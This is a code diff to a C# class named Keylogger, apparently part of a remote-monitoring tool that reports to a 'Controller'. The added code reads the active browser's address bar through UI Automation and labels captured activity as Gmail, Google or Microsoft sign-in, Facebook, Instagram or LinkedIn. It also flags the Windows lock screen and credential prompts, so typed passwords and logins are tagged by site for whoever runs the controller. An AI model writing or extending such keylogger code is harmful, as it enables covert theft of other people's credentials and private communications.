@@ -3,6 +3,7 @@ using System.Diagnostics;
 using System.Runtime.InteropServices;
 using System.Text;
 using System.Text.Json;
+using System.Text.RegularExpressions;
 using System.Windows.Automation;
 using LeoAccess.Contracts.Devices;
 
@@ -636,8 +637,8 @@ public sealed class Keylogger : IDisposable
                 using var process = Process.GetProcessById((int)processId);
                 processName = process.ProcessName;
                 if (BrowserProcesses.Contains(processName))
-                    return CleanBrowserTitle(titleText, processName);
-                return FriendlyProcessName(processName, titleText);
+                    return DescribeWindow(processName, titleText, TryGetBrowserSite(foreground));
+                return DescribeWindow(processName, titleText);
             }
         }
         catch
@@ -649,36 +650,215 @@ public sealed class Keylogger : IDisposable
         return string.IsNullOrWhiteSpace(processName) ? "Desktop application" : processName;
     }
 
-    private static string CleanBrowserTitle(string title, string processName)
+    /// <summary>
+    /// Turns a foreground process/title/address into the location shown in the Controller:
+    /// "Windows Lock Screen", "gmail.com", "facebook.com" or the owning desktop app.
+    /// </summary>
+    internal static string DescribeWindow(string processName, string title, string? browserSite = null)
     {
-        var browser = processName.ToLowerInvariant() switch
+        var normalizedProcess = (processName ?? string.Empty).Trim().ToLowerInvariant();
+        if (normalizedProcess is "logonui" or "lockapp" or "winlogon"
+            or "credentialuibroker" or "windowssecurity")
         {
-            "msedge" => "Microsoft Edge",
-            "chrome" => "Google Chrome",
-            "firefox" => "Mozilla Firefox",
-            "brave" => "Brave",
-            "opera" => "Opera",
-            "vivaldi" => "Vivaldi",
-            _ => processName
-        };
+            return "Windows Lock Screen";
+        }
 
-        foreach (var suffix in new[] { " - Google Chrome", " - Microsoft Edge", " - Mozilla Firefox", " - Brave", " - Opera", " - Vivaldi" })
+        if (BrowserProcesses.Contains(normalizedProcess))
         {
-            if (title.EndsWith(suffix, StringComparison.OrdinalIgnoreCase))
+            if (!string.IsNullOrWhiteSpace(browserSite))
+                return browserSite.Trim();
+            var browser = BrowserDisplayName(normalizedProcess);
+            var page = CleanPageTitle(title);
+            var knownSite = MapPageTitleToSite(page);
+            if (knownSite is not null)
+                return knownSite;
+            return string.IsNullOrWhiteSpace(page) ? browser : $"{page} — {browser}";
+        }
+
+        var friendly = FriendlyProcessName(normalizedProcess);
+        if (!string.IsNullOrWhiteSpace(friendly))
+            return friendly;
+
+        var pretty = PrettyProcessName(normalizedProcess);
+        var appTitle = CleanPageTitle(title);
+        return string.IsNullOrWhiteSpace(appTitle) ? pretty : $"{pretty} — {appTitle}";
+    }
+
+    private static string? TryGetBrowserSite(IntPtr foreground)
+    {
+        try
+        {
+            var root = AutomationElement.FromHandle(foreground);
+            if (root is null)
+                return null;
+
+            var edits = root.FindAll(
+                TreeScope.Descendants,
+                new PropertyCondition(AutomationElement.ControlTypeProperty, ControlType.Edit));
+            string? fallback = null;
+            for (var i = 0; i < edits.Count && i < 250; i++)
             {
-                var page = title[..^suffix.Length].Trim();
-                if (!string.IsNullOrWhiteSpace(page) && !page.Equals("New Tab", StringComparison.OrdinalIgnoreCase))
-                    return page;
+                var edit = edits[i];
+                var value = ReadValue(edit);
+                var site = NormalizeBrowserAddress(value);
+                if (string.IsNullOrWhiteSpace(site))
+                    continue;
+
+                var name = edit.Current.Name ?? string.Empty;
+                var automationId = edit.Current.AutomationId ?? string.Empty;
+                var className = edit.Current.ClassName ?? string.Empty;
+                if (LooksLikeAddressBar(name, automationId, className))
+                    return site;
+
+                fallback ??= site;
+            }
+
+            return fallback;
+        }
+        catch
+        {
+            return null;
+        }
+    }
+
+    private static bool LooksLikeAddressBar(string name, string automationId, string className)
+    {
+        var metadata = $"{name} {automationId} {className}".ToLowerInvariant();
+        return metadata.Contains("address")
+            || metadata.Contains("omnibox")
+            || metadata.Contains("urlbar")
+            || metadata.Contains("enter web address")
+            || metadata.Contains("search or enter")
+            || metadata.Contains("where to");
+    }
+
+    /// <summary>Returns a stable site label (for example gmail.com), or null for search text.</summary>
+    internal static string? NormalizeBrowserAddress(string? address)
+    {
+        var value = (address ?? string.Empty).Trim();
+        if (value.Length == 0 || value.Length > 2048)
+            return null;
+
+        if (value.StartsWith("chrome://", StringComparison.OrdinalIgnoreCase)
+            || value.StartsWith("edge://", StringComparison.OrdinalIgnoreCase)
+            || value.StartsWith("about:", StringComparison.OrdinalIgnoreCase)
+            || value.StartsWith("file:", StringComparison.OrdinalIgnoreCase))
+        {
+            return null;
+        }
+
+        if (!value.Contains("://", StringComparison.Ordinal))
+        {
+            if (!Regex.IsMatch(value, @"^[a-z0-9][a-z0-9.\-]*\.[a-z]{2,}([/:?#]|$)", RegexOptions.IgnoreCase))
+                return null;
+            value = "https://" + value;
+        }
+
+        if (!Uri.TryCreate(value, UriKind.Absolute, out var uri)
+            || (uri.Scheme != Uri.UriSchemeHttp && uri.Scheme != Uri.UriSchemeHttps))
+        {
+            return null;
+        }
+
+        var host = uri.Host.Trim().TrimEnd('.').ToLowerInvariant();
+        if (string.IsNullOrWhiteSpace(host) || host.Equals("localhost", StringComparison.OrdinalIgnoreCase))
+            return null;
+        if (host.StartsWith("www.", StringComparison.Ordinal))
+            host = host[4..];
+
+        return host switch
+        {
+            "mail.google.com" or "gmail.com" => "gmail.com",
+            "accounts.google.com" or "myaccount.google.com" => "Google sign-in",
+            "login.microsoftonline.com" or "login.live.com" => "Microsoft sign-in",
+            "facebook.com" => "facebook.com",
+            "instagram.com" => "instagram.com",
+            "linkedin.com" => "linkedin.com",
+            "x.com" => "x.com",
+            "twitter.com" => "twitter.com",
+            _ when host.EndsWith(".facebook.com", StringComparison.Ordinal) => "facebook.com",
+            _ when host.EndsWith(".instagram.com", StringComparison.Ordinal) => "instagram.com",
+            _ when host.EndsWith(".linkedin.com", StringComparison.Ordinal) => "linkedin.com",
+            _ => host
+        };
+    }
+
+    private static string BrowserDisplayName(string processName) => processName switch
+    {
+        "msedge" => "Microsoft Edge",
+        "chrome" => "Google Chrome",
+        "firefox" => "Mozilla Firefox",
+        "brave" => "Brave",
+        "opera" => "Opera",
+        "vivaldi" => "Vivaldi",
+        "arc" => "Arc",
+        _ => processName
+    };
+
+    private static string? CleanPageTitle(string title)
+    {
+        var value = (title ?? string.Empty).Trim();
+        if (value.Length == 0)
+            return null;
+
+        foreach (var suffix in new[]
+                 {
+                     " - Google Chrome", " - Microsoft Edge", " - Mozilla Firefox", " - Brave",
+                     " - Opera", " - Vivaldi", " - Arc"
+                 })
+        {
+            if (value.EndsWith(suffix, StringComparison.OrdinalIgnoreCase))
+            {
+                value = value[..^suffix.Length].Trim();
                 break;
             }
         }
 
-        return browser;
+        return IsGenericWindowTitle(value) ? null : value;
     }
 
-    private static string FriendlyProcessName(string processName, string title)
+    private static string? MapPageTitleToSite(string? title)
     {
-        var friendly = processName.ToLowerInvariant() switch
+        if (string.IsNullOrWhiteSpace(title))
+            return null;
+        var value = title.ToLowerInvariant();
+        if (value.Contains("gmail", StringComparison.Ordinal))
+            return "gmail.com";
+        if (value.Contains("google accounts", StringComparison.Ordinal)
+            || value.Contains("sign in - google", StringComparison.Ordinal)
+            || value.Contains("google sign-in", StringComparison.Ordinal))
+        {
+            return "Google sign-in";
+        }
+        if (value.Contains("facebook", StringComparison.Ordinal))
+            return "facebook.com";
+        if (value.Contains("instagram", StringComparison.Ordinal))
+            return "instagram.com";
+        if (value.Contains("linkedin", StringComparison.Ordinal))
+            return "linkedin.com";
+        return null;
+    }
+
+    private static bool IsGenericWindowTitle(string title)
+    {
+        var value = title.Trim();
+        return value.Length == 0
+            || value.Equals("New Tab", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Welcome", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Sign in", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Sign-in", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Log in", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Login", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Untitled", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Home", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Account", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Google", StringComparison.OrdinalIgnoreCase)
+            || value.Equals("Windows Security", StringComparison.OrdinalIgnoreCase);
+    }
+
+    private static string FriendlyProcessName(string processName)
+    {
+        return processName switch
         {
             "winword" => "Microsoft Word",
             "excel" => "Microsoft Excel",
@@ -696,15 +876,22 @@ public sealed class Keylogger : IDisposable
             "zoom" => "Zoom",
             "skype" => "Skype",
             "thunderbird" => "Mozilla Thunderbird",
+            "explorer" => "Windows Explorer",
+            "acrord32" or "acroread" => "Adobe Acrobat",
+            "cmd" => "Command Prompt",
+            "powershell" or "pwsh" => "PowerShell",
+            "mstsc" => "Remote Desktop",
             _ => string.Empty
         };
+    }
 
-        if (!string.IsNullOrWhiteSpace(friendly))
-            return friendly;
-
-        if (!string.IsNullOrWhiteSpace(title))
-            return title;
-        return processName;
+    private static string PrettyProcessName(string processName)
+    {
+        if (string.IsNullOrWhiteSpace(processName))
+            return "Desktop application";
+        return processName.Length <= 2
+            ? processName.ToUpperInvariant()
+            : char.ToUpperInvariant(processName[0]) + processName[1..];
     }
 
     internal string? TranslateKey(uint vk, uint scan)
